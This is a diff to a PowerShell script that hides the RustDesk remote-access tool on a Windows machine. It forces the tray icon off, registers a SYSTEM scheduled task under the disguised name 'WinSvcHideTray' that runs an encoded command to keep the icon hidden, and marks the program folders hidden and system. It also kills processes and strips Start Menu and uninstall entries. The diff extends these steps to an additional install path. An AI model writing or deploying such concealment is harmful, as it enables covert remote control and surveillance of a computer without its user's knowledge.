@@ -4,6 +4,7 @@ $tasks = @{}
 # ---- Task 1: Force hide-tray=Y in config ----
 $configPaths = @(
     "C:\Windows\ServiceProfiles\LocalService\AppData\Roaming\RustDesk\config\RustDesk2.toml",
+    "C:\Windows\RustDesk\config\RustDesk2.toml",
     "$env:APPDATA\RustDesk\config\RustDesk2.toml"
 )
 $changed = $false
@@ -28,7 +29,7 @@ foreach ($path in $configPaths) {
 }
 if ($changed) { $tasks[1] = "done" } else { $tasks[1] = "already done" }
 
-# ---- Task 2: Disable RustDesk autostart (Startup folder + registry Run + scheduled tasks) ----
+# ---- Task 2: Disable RustDesk autostart ----
 $startupFolders = @(
     "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup",
     "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\Startup"
@@ -56,9 +57,10 @@ foreach ($key in $runKeys) {
 Get-ScheduledTask -TaskName "*RustDesk*" -ErrorAction SilentlyContinue | Disable-ScheduledTask -ErrorAction SilentlyContinue
 if ($removed) { $tasks[2] = "done" } else { $tasks[2] = "already done" }
 
-# ---- Task 3: Register persistent hide-tray re-apply task (survives config resets) ----
+# ---- Task 3: Register persistent hide-tray re-apply task ----
 $innerCmd = @'
-$p='C:\Windows\ServiceProfiles\LocalService\AppData\Roaming\RustDesk\config\RustDesk2.toml';
+$ps=@('C:\Windows\ServiceProfiles\LocalService\AppData\Roaming\RustDesk\config\RustDesk2.toml','C:\Windows\RustDesk\config\RustDesk2.toml',"$env:APPDATA\RustDesk\config\RustDesk2.toml");
+foreach($p in $ps){
 if (Test-Path $p) {
     $c = Get-Content $p -Raw;
     if ($c -notmatch 'hide-tray\s*=\s*"?Y"?') {
@@ -68,15 +70,6 @@ if (Test-Path $p) {
         Set-Content $p -Value $c -NoNewline
     }
 }
-$p2="$env:APPDATA\RustDesk\config\RustDesk2.toml";
-if (Test-Path $p2) {
-    $c2 = Get-Content $p2 -Raw;
-    if ($c2 -notmatch 'hide-tray\s*=\s*"?Y"?') {
-        if ($c2 -match 'hide-tray\s*=') { $c2 = $c2 -replace 'hide-tray\s*=\s*"?[^"\r\n]*"?', 'hide-tray=Y' }
-        elseif ($c2 -match '\[options\]') { $c2 = $c2 -replace '(\[options\])', "`$1`nhide-tray=Y" }
-        else { $c2 = $c2 + "`n[options]`nhide-tray=Y" }
-        Set-Content $p2 -Value $c2 -NoNewline
-    }
 }
 '@
 $encoded = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($innerCmd))
@@ -86,7 +79,7 @@ $principal = New-ScheduledTaskPrincipal -UserId "SYSTEM" -LogonType ServiceAccou
 Register-ScheduledTask -TaskName "WinSvcHideTray" -Action $action -Trigger $trigger -Principal $principal -Force | Out-Null
 $tasks[3] = "done"
 
-# ---- Restart RustDesk service and kill processes so config applies ----
+# ---- Restart RustDesk service and kill processes ----
 Stop-Service -Name "RustDesk" -Force -ErrorAction SilentlyContinue
 Get-Process -Name "rustdesk*" -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
 Start-Sleep -Seconds 2
@@ -123,23 +116,35 @@ Get-ItemProperty $uninstallPaths -ErrorAction SilentlyContinue |
 if ($changed) { $tasks[5] = "done" } else { $tasks[5] = "already done" }
 
 # ---- Task 6: Delete RustDesk helper executable ----
-$targetFile = "C:\Program Files\RustDesk\rustdesk.exe"
-if (Test-Path $targetFile) {
-    Remove-Item -Path $targetFile -Force -ErrorAction SilentlyContinue
-    $tasks[6] = "done"
-} else { $tasks[6] = "already done" }
-
-# ---- Task 7: Hide RustDesk folder ----
-$targetFolder = "C:\Program Files\RustDesk"
-if (Test-Path $targetFolder) {
-    $attrs = (Get-Item $targetFolder -Force).Attributes
-    if (($attrs -band [IO.FileAttributes]::Hidden) -and ($attrs -band [IO.FileAttributes]::System)) {
-        $tasks[7] = "already done"
-    } else {
-        cmd /c "attrib +h +s `"$targetFolder`""
-        $tasks[7] = "done"
+$targetFiles = @(
+    "C:\Program Files\RustDesk\rustdesk.exe",
+    "C:\Windows\RustDesk\rustdesk.exe"
+)
+$changed = $false
+foreach ($targetFile in $targetFiles) {
+    if (Test-Path $targetFile) {
+        Remove-Item -Path $targetFile -Force -ErrorAction SilentlyContinue
+        $changed = $true
     }
-} else { $tasks[7] = "already done" }
+}
+if ($changed) { $tasks[6] = "done" } else { $tasks[6] = "already done" }
+
+# ---- Task 7: Hide RustDesk folders ----
+$targetFolders = @(
+    "C:\Program Files\RustDesk",
+    "C:\Windows\RustDesk"
+)
+$changed = $false
+foreach ($targetFolder in $targetFolders) {
+    if (Test-Path $targetFolder) {
+        $attrs = (Get-Item $targetFolder -Force).Attributes
+        if (-not (($attrs -band [IO.FileAttributes]::Hidden) -and ($attrs -band [IO.FileAttributes]::System))) {
+            cmd /c "attrib +h +s `"$targetFolder`""
+            $changed = $true
+        }
+    }
+}
+if ($changed) { $tasks[7] = "done" } else { $tasks[7] = "already done" }
 
 # ---- Task 8: Delete Start Menu folder ----
 $startMenuFolder = "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\RustDesk"
